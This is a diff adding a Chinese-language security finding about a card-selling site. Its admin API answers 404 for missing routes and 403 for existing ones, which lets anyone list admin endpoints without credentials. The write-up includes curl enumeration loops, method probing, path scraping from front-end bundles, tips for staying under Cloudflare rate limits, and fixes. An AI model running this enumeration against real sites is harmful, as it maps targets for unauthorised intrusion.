@@ -1,0 +1,91 @@
+# 管理 API 未认证路由存在性 oracle（404 Not Found vs 403 Not authenticated）
+
+## 一句话
+零凭据访问 `/api/admin/<路径>`：**不存在的路径**返回 `404 {"detail":"Not Found"}`（22B），**存在但需鉴权**的管理接口返回 `403 {"detail":"Not authenticated"}`（30B）。两级状态码与响应体逐字节稳定可分，可在无任何账号/Token/Cookie 条件下批量枚举该发卡台的全部后台管理 API。
+
+## 前置条件
+- 目标为 `/api/admin/*` 命名空间的自研管理后端（常见 FastAPI/Starlette 风格 `{"detail":...}` 错误体）。
+- 无需账号、Token、Cookie，仅需能访问该域。
+- 请求间保持 ≥4s 串行，避免触发 Cloudflare 限速/质询。
+- 必须 `curl -k --noproxy '*'` 直连（走 mitm 代理会改写响应体长度，造成假阴性）。
+- 桌面 Chrome UA。
+
+## 复现步骤
+
+### S0 两发基线（必须先做，否则后续判读全部作废）
+```bash
+H=https://<target>
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+
+# 阴性基线：不存在的管理路由
+curl -sS -k --noproxy '*' -A "$UA" -D - "$H/api/admin/__<rand>nonexist"
+# 期望 HTTP 404 / 22B / {"detail":"Not Found"}
+
+# 阳性对照：已知存在的管理路由
+curl -sS -k --noproxy '*' -A "$UA" -D - "$H/api/admin/config"
+# 期望 HTTP 403 / 30B / {"detail":"Not authenticated"}
+```
+判据：**404/22B 与 403/30B 两档并存**才成立。若两者都 404 或都 403，本条不成立。
+
+### S1 批量枚举
+```bash
+for p in bank-card cdk config orders users cards stats withdraw channels invite logs; do
+  curl -sS -k --noproxy '*' -A "$UA" \
+    -o /tmp/r.json -w "$p %{http_code} %{size_download}B " \
+    "$H/api/admin/$p?page=1&page_size=1"
+  cat /tmp/r.json; echo; sleep 4.5
+done
+```
+判读：
+| 响应 | 含义 |
+|---|---|
+| `403` + `{"detail":"Not authenticated"}` | 该管理接口**存在**，鉴权在位，未进业务层 |
+| `404` + `{"detail":"Not Found"}` | 该路径不存在 |
+| 其它（200/400/422/500） | 异常：可能鉴权被绕过或该接口有额外前置门，单独分析 |
+
+### S2 方法维度扩展
+同一路径换方法可进一步确认路由注册的方法集合（REST 路由常按方法分别注册）：
+```bash
+curl -sS -k --noproxy '*' -A "$UA" -X POST "$H/api/admin/cdk" -H 'Content-Type: application/json' -d '{}'
+curl -sS -k --noproxy '*' -A "$UA" -X PUT  "$H/api/admin/config" -H 'Content-Type: application/json' -d '{"configs":{}}'
+```
+实测四条（GET bank-card / GET cdk / POST cdk / PUT config）全部 403/30B 逐字节同形 ⇒ 写面路由同样存在且鉴权在位。
+
+### S3 从前端 chunk 补全候选路径
+枚举词表优先来自站点自身前端 bundle（比盲猜命中率高）：
+```bash
+# 从首页取所有 /assets/*.js，grep /api/admin/ 与路由 name
+curl -sS -k --noproxy '*' -A "$UA" "$H/" | grep -oE '/assets/[^"]+\.js' | sort -u
+for js in <上一步列表>; do
+  curl -sS -k --noproxy '*' -A "$UA" "$H$js" | grep -oE '/api/admin/[a-zA-Z0-9_/-]+' >> paths.txt
+done
+sort -u paths.txt
+```
+本实例从前端 chunk（public-*.js / clipboard-*.js / profile-*.js / BankCardManage-*.js）静态还原出 `cdk` / `bank-card` / `config` 等 6 条写面路由，与 oracle 判定结果一致。
+
+## 判据汇总
+1. `/api/admin/__<rand>nonexist` → 404 / 22B / `{"detail":"Not Found"}`；
+2. `/api/admin/config` → 403 / 30B / `{"detail":"Not authenticated"}`；
+3. 批量枚举中每条都能稳定落入这两档之一，且 403 组内响应逐字节相同；
+4. 前端 chunk 提取的真实路由与 403 组高度重合（交叉验证 oracle 准确率）。
+
+## 影响
+- 零凭据即可测绘后台管理 API 全集（本次确认 `cdk` / `bank-card` / `config` 等 6 条写面存在），为后续弱口令验证、鉴权绕过、越权测试提供精确目标清单，显著降低攻击面发现成本。
+- 本身不泄露业务数据，定级 low；但与「后台登录口无验证码/无锁定」「管理 API 鉴权实现缺陷」组合后会放大风险。
+
+## 失败时的常见原因
+| 现象 | 原因 / 处置 |
+|---|---|
+| 不存在路径也回 403 Not authenticated | 框架用统一鉴权中间件先于路由匹配（或全局兜底），oracle 不成立 |
+| 存在路径也回 404 | 该路径实际未注册，或方法不匹配（GET vs POST）；换方法重试 |
+| 全部返回 200 HTML 大页面 | 打到 SPA 兜底路由，不是 API 后端；确认 Host/前缀或 `--resolve` 钉源站 |
+| 响应体被改写 / 长度漂移 | 走了 mitm 代理；改 `--noproxy '*'` 直连 |
+| 403 但 body 是 Cloudflare 挑战页 | 出口脏或被限速；换出口/降低频率，先重跑 S0 基线 |
+| 404 但 body 是 nginx HTML | 打到了反代静态层，不是应用路由；换正确前缀或端口 |
+| 状态码 401 而非 403 | 该站鉴权实现不同（401 也可作为存在性信号），按实际两档重新校准 |
+| 429 / 1020 | 触发 CF 限速；等待后重试，保持 ≥4.5s 串行 |
+
+## 修复建议
+1. 对未认证请求统一返回 **401/403**，不要用 404/403 区分「路由存在」与「不存在」；或在边缘层对 `/api/admin/*` 统一前置鉴权，未认证一律 403 且不区分路径。
+2. 管理 API 前缀使用不可预测的随机基路径（仅降低扫描效率，不能替代鉴权）。
+3. 对 `/api/admin/*` 增加统一速率限制与告警，监控批量 403/404 探测。
